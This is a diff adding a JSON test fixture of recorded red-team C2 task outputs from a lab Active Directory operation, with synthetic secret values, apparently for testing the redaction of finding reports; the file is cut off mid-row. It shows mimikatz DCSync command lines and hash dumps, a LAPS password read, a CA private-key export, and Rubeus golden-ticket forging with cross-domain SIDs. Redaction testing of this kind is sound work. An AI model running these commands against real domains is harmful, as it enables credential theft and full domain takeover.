@@ -1,0 +1,186 @@
+{
+ "provenance": {
+  "kind": "recorded Mythic task output with synthetic secret values and renamed identities",
+  "description": "The proving tasks' output (and three tasks' display parameters) from reset-20261205-1024's mythic_db.pgdump (operation 1, 2026-12-05), parsed in memory. Layout, labels and line structure are as recorded. synthetic-value: every hex run of 16+, base64 run of 40+, LAPS password value, Sage pfx secret and Mythic credential-store value was replaced by a deterministic synthetic value of the same alphabet and length (86 distinct values); `credential_store` holds the store's entries with the same synthetic values, for known-value redaction. No real secret is present. Identities renamed as in ghostwriter_weakness_ledgers.json.",
+  "source": "export_fixtures.py in Sage .sage_history/2026/12/diagnostics/ghostwriter-finding-drafts/"
+ },
+ "rows": [
+  {
+   "task_id": "16",
+   "part": "output",
+   "command": "execute_pe",
+   "describes": "DCSync of the child domain's krbtgt (proves row 6, GPO chain)",
+   "text": "[Debug] New command line via PEB: \"mimikatz.exe\" \"lsadump::dcsync /domain:child.lab.local /dc:DC02.CHILD.LAB.LOCAL /user:CHILD\\krbtgt\"\r\n[*] Calling PE entry point...\r\n\r\n  .#####.   mimikatz 2.2.0 (x64) #19041 Dec  1 2021 12:21:44\r\n .## ^ ##.  \"A La Vie, A L'Amour\" - (oe.eo)\r\n ## / \\ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )\r\n ## \\ / ##       > https://blog.gentilkiwi.com/mimikatz\r\n '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )\r\n  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/\r\n\r\nmimikatz(commandline) # lsadump::dcsync /domain:child.lab.local /dc:DC02.CHILD.LAB.LOCAL /user:CHILD\\krbtgt\r\n[DC] 'child.lab.local' will be the domain\r\n[DC] 'DC02.CHILD.LAB.LOCAL' will be the DC server\r\n[DC] 'CHILD\\krbtgt' will be the user account\r\n[rpc] Service  : ldap\r\n[rpc] AuthnSvc : GSS_NEGOTIATE (9)\r\n\r\nObject RDN           : krbtgt\r\n\r\n** SAM ACCOUNT **\r\n\r\nSAM Username         : krbtgt\r\nAccount Type         : 30000000 ( USER_OBJECT )\r\nUser Account Control : 00000202 ( ACCOUNTDISABLE NORMAL_ACCOUNT )\r\nAccount expiration   : \r\nPassword last change : 7/9/2026 7:08:41 PM\r\nObject Security ID   : S-1-5-21-7000-8000-9000-502\r\nObject Relative ID   : 502\r\n\r\nCredentials:\r\n  Hash NTLM: a77e43067593d231665d5a902a06e66a\r\n    ntlm- 0: a77e43067593d231665d5a902a06e66a\r\n    lm  - 0: d7bc28d0426c30cbb950e4f1e2a22b42\r\n\r\nSupplemental Credentials:\r\n* Primary:NTLM-Strong-NTOWF *\r\n    Random Value : e21e8f9b33ef60adfbe76dcc79b7a481\r\n\r\n* Primary:Kerberos-Newer-Keys *\r\n    Default Salt : CHILD.LAB.LOCALkrbtgt\r\n    Default Iterations : 4096\r\n    Credentials\r\n      aes256_hmac       (4096) : 02b57a4435eb0db6950d5e18f023d257cc76ed363cf91af882161929e0685de8\r\n      aes128_hmac       (4096) : 3fade4221e7bfc950562f610d3cbf8e5\r\n      des_cbc_md5       (4096) : f61635b1ad305ba3\r\n\r\n* Primary:Kerberos *\r\n    Default Salt : CHILD.LAB.LOCALkrbtgt\r\n    Credentials\r\n      des_cbc_md5       : f61635b1ad305ba3\r\n\r\n* Packages *\r\n    NTLM-Strong-NTOWF\r\n\r\n* Primary:WDigest *\r\n    01  29c67d76bf98f4377d3363965ee86125\r\n    02  951d31f2f2cc7f5d7d0f98c79eeb37c9\r\n    03  f03bdb51708bac13b24cb3aee7d44eb6\r\n    04  29c67d76bf98f4377d3363965ee86125\r\n    05  951d31f2f2cc7f5d7d0f98c79eeb37c9\r\n    06  f1a6764e164d02c86c2c6be4e9642665\r\n    07  29c67d76bf98f4377d3363965ee86125\r\n    08  5b31e51e05cf2acada8e1741e9c32776\r\n    09  5b31e51e05cf2acada8e1741e9c32776\r\n    10  e6bf173971754575c771d494e30e5033\r\n    11  5b093f2f2f1db09390b35673b4652299\r\n    12  5b31e51e05cf2acada8e1741e9c32776\r\n    13  37c1cee9e9fb13a037de50ffcc39582d\r\n    14  5b093f2f2f1db09390b35673b4652299\r\n    15  51a2ee0a9003e06fe9d5b8a96f94fcbf\r\n    16  51a2ee0a9003e06fe9d5b8a96f94fcbf\r\n    17  1c73d7373e1c6fff96d685bad647e078\r\n    18  b529e48796df22e4e09c99961c496d63\r\n    19  d7c4c79c93331db0b8b2674c66dd3833\r\n    20  64ee0578f6dab12eeb86d543dd22f05c\r\n    21  8eadb40ebff4544870cdeeec058c4667\r\n    22  8eadb40ebff4544870cdeeec058c4667\r\n    23  d0f9b34704161ba323dffcc19bc7c57c\r\n    24  e17bac028b6278bc63908d132f703193\r\n    25  e17bac028b6278bc63908d132f703193\r\n    26  fdda32a56e21043720e295e844e52cf9\r\n    27  a825a7cb639449656d0796387b56a363\r\n    28  603daef387156b869c1a1d35bcbceb60\r\n    29  8c5d868c39d8a57aa7fb43eb8803f74f\r\n\r\n\n[*] PE function returned with exit code: 0\r\n\n[*] Process exited"
+  },
+  {
+   "task_id": "31",
+   "part": "output",
+   "command": "execute_pe",
+   "describes": "DCSync of alice in the parent domain (proves row 10, GPO chain)",
+   "text": "[Debug] New command line via PEB: \"mimikatz.exe\" \"lsadump::dcsync /domain:lab.local /dc:DC01.LAB.LOCAL /user:LAB\\alice\"\r\n[*] Calling PE entry point...\r\n\r\n  .#####.   mimikatz 2.2.0 (x64) #19041 Dec  1 2021 12:21:44\r\n .## ^ ##.  \"A La Vie, A L'Amour\" - (oe.eo)\r\n ## / \\ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )\r\n ## \\ / ##       > https://blog.gentilkiwi.com/mimikatz\r\n '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )\r\n  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/\r\n\r\nmimikatz(commandline) # lsadump::dcsync /domain:lab.local /dc:DC01.LAB.LOCAL /user:LAB\\alice\r\n[DC] 'lab.local' will be the domain\r\n[DC] 'DC01.LAB.LOCAL' will be the DC server\r\n[DC] 'LAB\\alice' will be the user account\r\n[rpc] Service  : ldap\r\n[rpc] AuthnSvc : GSS_NEGOTIATE (9)\r\n\r\nObject RDN           : alice\r\n\r\n** SAM ACCOUNT **\r\n\r\nSAM Username         : alice\r\nAccount Type         : 30000000 ( USER_OBJECT )\r\nUser Account Control : 00010200 ( NORMAL_ACCOUNT DONT_EXPIRE_PASSWD )\r\nAccount expiration   : \r\nPassword last change : 7/9/2026 7:25:13 PM\r\nObject Security ID   : S-1-5-21-1000-2000-3000-1115\r\nObject Relative ID   : 1115\r\n\r\nCredentials:\r\n  Hash NTLM: 9ea03f42edcaea2f602c138112d95cc3\r\n    ntlm- 0: 9ea03f42edcaea2f602c138112d95cc3\r\n    lm  - 0: da2fba3beca3fd09dd309c62623b44c2\r\n\r\nSupplemental Credentials:\r\n* Primary:NTLM-Strong-NTOWF *\r\n    Random Value : 0b7d20104aa66c6a09b91e893c6e7171\r\n\r\n* Primary:Kerberos-Newer-Keys *\r\n    Default Salt : LAB.LOCALalice\r\n    Default Iterations : 4096\r\n    Credentials\r\n      aes256_hmac       (4096) : 93d6513c4702ded55c653da71a4fc022468153824ec1af40124f5ede2fd2b72a\r\n      aes128_hmac       (4096) : df1d607331aa7fa8f194c7b7ff8f31fa\r\n      des_cbc_md5       (4096) : a60abfced42dd343\r\n\r\n* Primary:Kerberos *\r\n    Default Salt : LAB.LOCALalice\r\n    Credentials\r\n      des_cbc_md5       : a60abfced42dd343\r\n\r\n* Packages *\r\n    NTLM-Strong-NTOWF\r\n\r\n* Primary:WDigest *\r\n    01  0181bb390b6a2277d2d55016241572dd\r\n    02  99f2a14b2ba0bc34cef992ef15215583\r\n    03  a652fcd8095f2c8cf6cb147fe97354ee\r\n    04  0181bb390b6a2277d2d55016241572dd\r\n    05  99f2a14b2ba0bc34cef992ef15215583\r\n    06  248ba91bbeec5b7bff17dee98741f023\r\n    07  0181bb390b6a2277d2d55016241572dd\r\n    08  e0a7d70dc54e55c0d912c3aa28ebda4e\r\n    09  e0a7d70dc54e55c0d912c3aa28ebda4e\r\n    10  20cbb0810888b0903d4069c0fa1ced02\r\n    11  ea535bf6055c7c6573ca1145385e6612\r\n    12  e0a7d70dc54e55c0d912c3aa28ebda4e\r\n    13  d41cdeeda8f8bbafd8d6304f88fa1157\r\n    14  ea535bf6055c7c6573ca1145385e6612\r\n    15  59603ad0bfab275324b5d584d8d97e28\r\n    16  59603ad0bfab275324b5d584d8d97e28\r\n    17  340ca93a441c226c84771ac752a0dddc\r\n    18  ef5ae82db6ad685c5bc9d9f96d2d405d\r\n    19  2ed48ecc5d6ab3427ba88f49ac2bc410\r\n    20  1ab26f67bfe6369e8092b21dc33c55d1\r\n    21  4d4e3c532343b219d93e8604be93519f\r\n    22  4d4e3c532343b219d93e8604be93519f\r\n    23  ca2c64ccf5bf80d4d8a93548e6a25216\r\n    24  0446e764bf0f086269aae54b679fb6be\r\n    25  0446e764bf0f086269aae54b679fb6be\r\n    26  0c63cacab8a990fc42ff7b7f008a4434\r\n    27  27eca7da58aa966e499c96af071d68ce\r\n    28  c0cbe7737d5bd78444ea54cab00835e7\r\n    29  cbfe16ce6c759e1f5f7b705bd21d40d5\r\n\r\n\n[*] PE function returned with exit code: 0\r\n\n[*] Process exited"
+  },
+  {
+   "task_id": "39",
+   "part": "output",
+   "command": "powerpick",
+   "describes": "LDAP read of the managed local administrator password (proves row 12, LAPS weakness)",
+   "text": "samaccountname=FSRV01$\r\ndnshostname=fsrv01.foreign.test\r\nadspath=LDAP://FDC01.FOREIGN.TEST/CN=FSRV01,OU=Laps,DC=foreign,DC=local\r\nms-mcs-admpwd=AXQPncD4SRYEBS\r\ndistinguishedname=CN=FSRV01,OU=Laps,DC=foreign,DC=local\r\nms-mcs-admpwdexpirationtime=335764358646486469\r\n"
+  },
+  {
+   "task_id": "47",
+   "part": "output",
+   "command": "cat",
+   "describes": "CA key export proof file (proves row 15, LAPS chain)",
+   "text": "SAGE_CA_EXPORT_PROOF_fsrv01_2\r\nCA_HOST=FSRV01\r\nCERTUTIL_BACKUP_OUTPUT_BEGIN\r\nBacked up keys and certificates for fsrv01.foreign.test\\FOREIGN-CA to C:\\Windows\\Temp\\sage_ca_export_fsrv01_2_backup\\FOREIGN-CA.p12.\r\nCertUtil: -backupKey command completed successfully.\r\nCERTUTIL_BACKUP_OUTPUT_END\r\nCA_EXPORT_STATUS=OK\r\nCA_SUBJECT=CN=FOREIGN-CA, DC=foreign, DC=local\r\nCA_ISSUER=CN=FOREIGN-CA, DC=foreign, DC=local\r\nCA_THUMBPRINT=D25BADB6C94261B5D07B09E01AEAAFF3C7996825\r\nCA_PFX_PATH=C:\\Windows\\Temp\\sage_ca_export_fsrv01_2_backup\\FOREIGN-CA.p12\r\nPFX_SHA256=ee39ef22e95b0984cf442bffe87537163b1f215ceb644fec4538e96d7a26ce0f\r\nPFX_ARTIFACT_ID=2b23a518-6adf-4b13-aef8-f6aaa4094fff\r\nPFX_BASE64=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\r\n"
+  },
+  {
+   "task_id": "19",
+   "part": "output",
+   "command": "execute_assembly",
+   "describes": "Rubeus golden ticket output (base64 kirbi)",
+   "text": "\r\n   ______        _                      \r\n  (_____ \\      | |                     \r\n   _____) )_   _| |__  _____ _   _  ___ \r\n  |  __  /| | | |  _ \\| ___ | | | |/___)\r\n  | |  \\ \\| |_| | |_) ) ____| |_| |___ |\r\n  |_|   |_|____/|____/|_____)____/(___/\r\n\r\n  v2.3.3 \r\n\r\n[*] Action: Build TGT\r\n\r\n[*] Building PAC\r\n\r\n[*] Domain         : CHILD.LAB.LOCAL (CHILD)\r\n[*] SID            : S-1-5-21-7000-8000-9000\r\n[*] UserId         : 500\r\n[*] Groups         : 520,512,513,519,518\r\n[*] ExtraSIDs      : S-1-5-21-1000-2000-3000-519\r\n[*] ServiceKey     : 9D446FB550D4F1232927CA228F6242CFFCDB96EC838B540293DD0FCDBB28142A\r\n[*] ServiceKeyType : KERB_CHECKSUM_HMAC_SHA1_96_AES256\r\n[*] KDCKey         : 9D446FB550D4F1232927CA228F6242CFFCDB96EC838B540293DD0FCDBB28142A\r\n[*] KDCKeyType     : KERB_CHECKSUM_HMAC_SHA1_96_AES256\r\n[*] Service        : krbtgt\r\n[*] Target         : child.lab.local\r\n\r\n[*] Generating EncTicketPart\r\n[*] Signing PAC\r\n[*] Encrypting EncTicketPart\r\n[*] Generating Ticket\r\n[*] Generated KERB-CRED\r\n[*] Forged a TGT for 'Administrator@child.lab.local'\r\n\r\n[*] AuthTime       : 12/5/2026 3:09:31 AM\r\n[*] StartTime      : 12/5/2026 3:09:31 AM\r\n[*] EndTime        : 12/5/2026 1:09:31 PM\r\n[*] RenewTill      : 12/12/2026 3:09:31 AM\r\n\r\n[*] base64(ticket.kirbi):\r\n\r\n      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\r\n\r\n\r\n"
+  },
+  {
+   "task_id": "37",
+   "part": "output",
+   "command": "ticket_store_list",
+   "describes": "ticket store listing (base64 tickets)",
+   "text": "[{\"client_fullname\":\"alice@LAB.LOCAL\",\"encryption_type\":\"aes256_cts_hmac_sha1\",\"end_time\":\"12\\/5\\/2026 6:12:33 PM\",\"luid\":\"0x0\",\"renew_time\":\"12\\/12\\/2026 8:12:33 AM\",\"service_fullname\":\"krbtgt\\/lab.local@LAB.LOCAL\",\"start_time\":\"12\\/5\\/2026 8:12:33 AM\",\"ticket\":\"tlBwiLzNA4xs36drtilzlEW+jMJ7kgGFI3YukX7dFwyzUKRVYVu46Ap4D52xalq+mIzfbhvYAlbIV4ohqiRxKO3KjTmqFP5OxdXHfGP8ZkdQjQFKFlUqtSQcKpwXTNLI3xV1CXQy4loFUJhlcOedG4KRynjP36HJXIedTal4Z9x8wHgHxPkvyU44Iz5PX7YlbbCEZd9Z+y7Xl1E1dH7D43DHaiDgu\\TO8G9JuT+H2oXBTWJqhz4tcZCRb3QhUicCLj6N7nOXsPRfCrtn0cntdw6/pCOZtg6rzrmeow8f0dkTwRbqfB2uK9\\ndZ6lb75M7NUHX7uDwYtGEHqAVeth8bXlm+QGuduFJV+knlDTCIjQDjb8Ibm6SRmGoqzrz13U+bd8l01p6meFSpoOp+TMXPj4hkdzfVMkMcmeHJY\\GkzHISCm5t2n/F+cAFfLiFxaAaz25NofbxBCGPtWlUrEkoUn00qTOwLSdk2ubA\\dEfkRsrVHur1OHWPgc7l4az+RUb3TxqIRk5Ulo8iis4kUbYJhIUZj4ctIT/D05ObxdSCCiphMOvRYj64RC9sD7Vv0cHhk3i\\7shmRL5UzkojVJzcvR4glZ2iYGkadK/bWmz2wHYVJi6qg9XPepF\\/u9\\QKlakYxp0avAv4tX0cyRrqZG8A1zunwAuShYnFB/DxxQoPzHKZNL3zyF2\\/ybOVEmBMYgvbUs0b0FArWzn8gv\\Ro17H9Fyt5xW3gOiZZXNkCdRdvloNjr9EiJMXhXp3fiwefXebQ8j7iBWPT2WXcBkHn37e5M+vvFhNKk5D+k+\\NRSHGLYZAULxrRUSJ75+vnCl5x40x+VjcBiqtqKvE94j5P0LTL\\/g2a3jY0k7RwQpxGrwy\\Sr/W+SZGA6e8zo/QZUMOP4jEABEzDsmaOf6HOcVdfrNLFnhnAvatJN8rQm7o5dnNGoxn2fmbivhru9vd1Y2j2rx6ga2d\\/RozGz+7Vfx\\/N+gKFdWXqKS7ib4HLwqrCthhq+1Tke\\/rnL2uDPRhJ3ynK+9OD5\\lZGt1kPxU6w7GmuooczkFitmfa0IivB7+btn2JPAx7I/QPUsZikAaG3QBRJjUmK6JcA2RZN2JmU\\tDVlHWYAJdQqFvKjxF0SfhZLvwRYnTjb7R7PWQrKmT\\3cSkDN2h2tA34IlXWL6apOeQXdAsNGfbqNDlV6QyqFqWcC04mYpCmD9NehdaEjr3G\\/f\\9Nh5DsHvv/RAcP09Eabm5s1Z412fLRLEDOBfbSvd/lT1V8vv4zYG21jOrvSf+WGtSTcL2LgaUgrrGDQMnuvvFAXtqp/99ZQ/DvaIYzhq70wlbYqwziPvu67A8\\fHDrXNdzEyigqoHFAn6jqFeK5aXyMceswFY83qxAnTYL3tL/1auweW5VmpWNaaEfB7\\/hNKNxZNx5D33gZvIMFEMSOxv19S\\JcXUm/pvaWfvbVdIltOc6txqdN0RCFYH8mqVTgn2cQbYlr7GCCllztp8mjxONPrbrkaz3MuK7sxxj+P+D1HAJV\\/0n5mqUV\\/aittnHiHv\\NtdbaOB3IQ9ru8KGhcBa9CAYYJtp7+YLJfkLWuI+G3gAeoouRrW\\W9gSyCtLXFtSUkCsMR4HStQKgptOd28bGgNsJIn+1+7DkTtEHp/8cX5rL7i/K+EB6\\htgT83qVRs3AsCbnqSI083+7QUkGKhk50iwfh/0fTlMw70YaIEcSktqmr6iRI8bqZxzGHr6sZP0SsJ0j+fPP5lDyy7p4w+MzX4cZlDSrWUYaI6svEDe\\rCGHd4BHyADVndhPVp4Ci6nZ2S7psO8ruPdoOT3M+LW0V3Z8Hfy1w3zUsB5GdloBmwpz5wNZeQGAZ1j+VUMNfL+juYTIjXGEvHk8m9c6kR41S7B8mGryMT2R0ni6VjoBkUsw2uEusp9vYQyk5x7pGJU/U0HsF8OX7sTxvl4Yx3xxeJg+ao5nhVQHS8vH/URB8thryZLVZbS/n4eYmRTWnmTFBOK0QgqxFh4w3LrB/cEHWJEjMVJyENmmL7VpV7oA20mQTeOxdCepC/i1a9/orqMNPCl+gHvMSD4TeToMixkBz2O42l2O3/ZlhcLHiTsHID/vvKg1AwnZRe1ShGcM7oFd6rjZzX7MehZW1gKeevCEzmxJ6h5tp1nEVnvJ+LKReZK7j/Ea79XmKIC1YUb8mfdoL/64/Y/lTcGDfF=\",\"ticket_flags\":\"NameCanonicalize, PreAuthent, Initial, Renewable, Forwardable\"}]"
+  },
+  {
+   "task_id": "53",
+   "part": "output",
+   "command": "powerpick",
+   "describes": "certificate authentication proof (proves row 16, no secrets)",
+   "text": "SAGE_CERT_AUTH_PROOF_administrator_foreign_local_2\r\nCERT_AUTH_METHOD=schannel-ldap\r\nCERT_AUTH_DOMAIN=foreign.test\r\nCERT_AUTH_ACCOUNT=administrator\r\nCERT_AUTH_TRANSPORT=ldaps\r\nCERT_AUTH_PORT=636\r\nCERT_AUTH_LDAP_BIND=True\r\nCERT_AUTH_WHOAMI=u:FOREIGN\\Administrator\r\nDA_ONLY_READ_OP=domain-sacl\r\nDA_SACL_STATUS=sacl\r\nDA_SACL_ACE_COUNT=8\r\nCONTROL_BIND=True\r\nCONTROL_WHOAMI=u:CHILD\\Administrator\r\nCONTROL_SACL_STATUS=no-sd\r\nCONTROL_SACL_ACE_COUNT=-1\r\nDA_ONLY_READ_PROVEN=True\r\nCERT_AUTH_USER_DN=CN=Administrator,CN=Users,DC=foreign,DC=local\r\nCERT_AUTH_MEMBER_OF=CN=Group Policy Creator Owners,CN=Users,DC=foreign,DC=local\r\nCERT_AUTH_MEMBER_OF=CN=Domain Admins,CN=Users,DC=foreign,DC=local\r\nCERT_AUTH_MEMBER_OF=CN=Enterprise Admins,CN=Users,DC=foreign,DC=local\r\nCERT_AUTH_MEMBER_OF=CN=Schema 